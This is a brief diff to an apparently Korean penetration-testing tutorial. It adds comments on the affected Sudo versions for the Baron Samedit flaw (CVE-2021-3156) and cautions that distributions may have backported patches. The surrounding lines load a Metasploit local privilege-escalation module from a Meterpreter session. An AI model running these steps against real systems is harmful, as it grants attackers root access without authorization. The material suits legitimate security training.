@@ -235,6 +235,9 @@ $ exit
 Meterpreter로 돌아온 뒤 `background`로 `msfconsole`에 복귀하여 실행한다.
 
 ```text
+# Baron Samedit (CVE-2021-3156): Sudo 1.8.2~1.8.31p2 및 1.9.0~1.9.5p1이 영향 범위
+# 배포판이 보안 패치를 적용했을 수 있으므로 버전 번호만으로 취약 여부를 확정하지 않는다.
+
 # Sudo 관련 모듈 검색 및 적용 조건 확인
 search sudo
 use exploit/linux/local/sudo_baron_samedit
